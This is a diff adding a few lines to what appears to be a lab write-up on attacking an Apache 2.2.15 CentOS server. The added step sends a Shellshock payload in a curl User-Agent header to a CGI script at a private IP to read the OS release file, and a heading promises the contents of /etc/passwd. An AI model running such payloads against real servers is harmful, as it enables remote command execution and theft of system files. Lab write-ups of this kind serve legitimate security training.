@@ -73,4 +73,13 @@ Apache httpd 2.2.15 (CentOS)
 
 [source](https://www.geeksforgeeks.org/linux-unix/uname-command-in-linux-with-examples/)
 
+* shows current OS
+
+`curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/redhat-release' bash -s :'' http://10.0.5.23/cgi-bin/status`
+
+<img width="1007" height="84" alt="image" src="https://github.com/user-attachments/assets/7133bec0-b6c6-48c5-8a61-209f5ec19a0d" />
+
+* show contents of /etc/passwd
+
+
 ## Part 5
